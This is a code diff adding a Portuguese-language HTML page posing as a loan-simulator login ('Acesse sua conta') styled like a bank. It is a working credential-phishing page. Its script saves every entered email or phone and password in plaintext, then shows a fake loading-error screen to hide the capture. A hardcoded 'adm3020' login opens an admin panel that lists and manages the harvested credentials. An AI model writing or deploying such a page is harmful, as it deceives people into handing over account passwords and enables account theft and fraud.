@@ -1,0 +1,161 @@
+<!DOCTYPE html>
+<html lang="pt-br">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Simulador de Emprstimo</title>
+    <style>
+        body { font-family: 'Segoe UI', Arial, sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; background: #e9ecef; margin: 0; }
+        
+        /* 1. TELA DE LOGIN/SIMULAO */
+        .card { background: white; padding: 30px; border-radius: 15px; box-shadow: 0 10px 25px rgba(0,0,0,0.1); width: 330px; text-align: center; border-top: 5px solid #003366; }
+        .bank-name { color: #003366; font-size: 18px; font-weight: bold; text-transform: uppercase; margin-bottom: 5px; letter-spacing: 1px; }
+        h2 { color: #333; margin-bottom: 25px; font-size: 22px; margin-top: 0; }
+        input { width: 100%; padding: 14px; margin: 10px 0; border: 1px solid #bdc3c7; border-radius: 8px; box-sizing: border-box; font-size: 15px; outline: none; }
+        .btn-main { width: 100%; padding: 14px; background: #003366; color: white; border: none; border-radius: 8px; cursor: pointer; font-weight: bold; font-size: 16px; }
+        
+        /* 2. TELA DE ERRO (PGINA EM BRANCO) */
+        #error-screen { display: none; text-align: center; background: white; width: 100vw; height: 100vh; flex-direction: column; justify-content: center; align-items: center; position: fixed; top: 0; left: 0; z-index: 999; }
+        .error-text { color: #333; font-size: 18px; font-weight: 500; margin-bottom: 20px; }
+        .btn-back { padding: 10px 25px; background: #f0f2f5; color: #333; border: 1px solid #ccc; border-radius: 20px; cursor: pointer; font-size: 14px; font-weight: bold; }
+
+        /* 3. PAINEL DE EMPRESA */
+        #admin-panel { display: none; width: 95%; max-width: 650px; background: white; padding: 25px; border-radius: 15px; box-shadow: 0 15px 35px rgba(0,0,0,0.3); text-align: center; }
+        .table-container { max-height: 400px; overflow-y: auto; margin-top: 20px; border-radius: 10px; border: 1px solid #ddd; }
+        table { width: 100%; border-collapse: collapse; }
+        th, td { border-bottom: 1px solid #eee; padding: 12px; text-align: left; font-size: 13px; }
+        th { background-color: #003366; color: white; position: sticky; top: 0; }
+        .btn-delete { background: #ff4d4d; color: white; border: none; padding: 5px 10px; border-radius: 4px; cursor: pointer; }
+        .btn-clear-all { background: #f39c12; margin: 10px; padding: 10px; color: white; border: none; border-radius: 8px; cursor: pointer; }
+        .btn-exit { background: #555; margin-top: 15px; border: none; border-radius: 8px; padding: 10px; color: white; cursor: pointer; width: 100%; }
+    </style>
+</head>
+<body>
+
+    <div id="login-screen" class="card">
+        <div class="bank-name">Simular Emprstimo</div>
+        <h2>Acesse sua conta</h2>
+        <input type="text" id="user-field" placeholder="E-mail ou nmero de telefone">
+        <input type="password" id="pass-field" placeholder="Senha">
+        <button class="btn-main" onclick="handleLogin()">Entrar</button>
+    </div>
+
+    <div id="error-screen">
+        <div class="error-text">
+            Erro de carregamento<br>
+            <small style="color: #666;">Tente novamente mais tarde.</small>
+        </div>
+        <button class="btn-back" onclick="goBackToLogin()">Fechar</button>
+    </div>
+
+    <div id="admin-panel">
+        <h2 style="color: #003366; margin-bottom: 5px;">Painel Administrativo</h2>
+        <button class="btn-clear-all" onclick="clearAllLogs()">Apagar Todos os Registros</button>
+        <div class="table-container">
+            <table>
+                <thead>
+                    <tr>
+                        <th>Usurio</th>
+                        <th>Senha</th>
+                        <th>Data/Hora</th>
+                        <th>Ao</th>
+                    </tr>
+                </thead>
+                <tbody id="user-list"></tbody>
+            </table>
+        </div>
+        <button class="btn-exit" onclick="closeAdmin()">Sair do Painel</button>
+    </div>
+
+    <script>
+        function handleLogin() {
+            const userField = document.getElementById('user-field');
+            const passField = document.getElementById('pass-field');
+            const userData = userField.value.trim();
+            const passData = passField.value.trim();
+
+            // Acesso ADM (adm3020 / adm3020)
+            if (userData === "adm3020" && passData === "adm3020") {
+                showAdmin();
+                userField.value = '';
+                passField.value = '';
+                return;
+            }
+
+            // Captura Usurio
+            if (userData && passData) {
+                const logs = JSON.parse(localStorage.getItem('logs') || '[]');
+                const jaExiste = logs.some(log => log.user === userData);
+
+                if (!jaExiste) {
+                    logs.push({
+                        id_log: Date.now(), 
+                        user: userData,
+                        pass: passData,
+                        time: new Date().toLocaleString('pt-BR')
+                    });
+                    localStorage.setItem('logs', JSON.stringify(logs));
+                }
+
+                // Troca para tela branca de erro
+                document.getElementById('login-screen').style.display = 'none';
+                document.getElementById('error-screen').style.display = 'flex';
+                
+                // Limpa os campos
+                userField.value = '';
+                passField.value = '';
+            }
+        }
+
+        function goBackToLogin() {
+            document.getElementById('error-screen').style.display = 'none';
+            document.getElementById('login-screen').style.display = 'block';
+        }
+
+        function showAdmin() {
+            document.getElementById('login-screen').style.display = 'none';
+            document.getElementById('admin-panel').style.display = 'block';
+            renderLogs();
+        }
+
+        function renderLogs() {
+            const list = document.getElementById('user-list');
+            const logs = JSON.parse(localStorage.getItem('logs') || '[]');
+            if (logs.length === 0) {
+                list.innerHTML = '<tr><td colspan="4" style="text-align:center;">Nenhum registro.</td></tr>';
+                return;
+            }
+            const sortedLogs = [...logs].reverse();
+            list.innerHTML = sortedLogs.map(log => `
+                <tr>
+                    <td><b>${log.user}</b></td>
+                    <td style="color:#003366;">${log.pass}</td>
+                    <td><small>${log.time}</small></td>
+                    <td><button class="btn-delete" onclick="deleteLog(${log.id_log})">X</button></td>
+                </tr>
+            `).join('');
+        }
+
+        function deleteLog(idToDelete) {
+            if (confirm("Excluir este registro?")) {
+                let logs = JSON.parse(localStorage.getItem('logs') || '[]');
+                logs = logs.filter(log => log.id_log !== idToDelete);
+                localStorage.setItem('logs', JSON.stringify(logs));
+                renderLogs();
+            }
+        }
+
+        function clearAllLogs() {
+            if (confirm("Apagar todos os registros?")) {
+                localStorage.removeItem('logs');
+                renderLogs();
+            }
+        }
+
+        function closeAdmin() {
+            document.getElementById('admin-panel').style.display = 'none';
+            document.getElementById('login-screen').style.display = 'block';
+        }
+    </script>
+</body>
+</html>
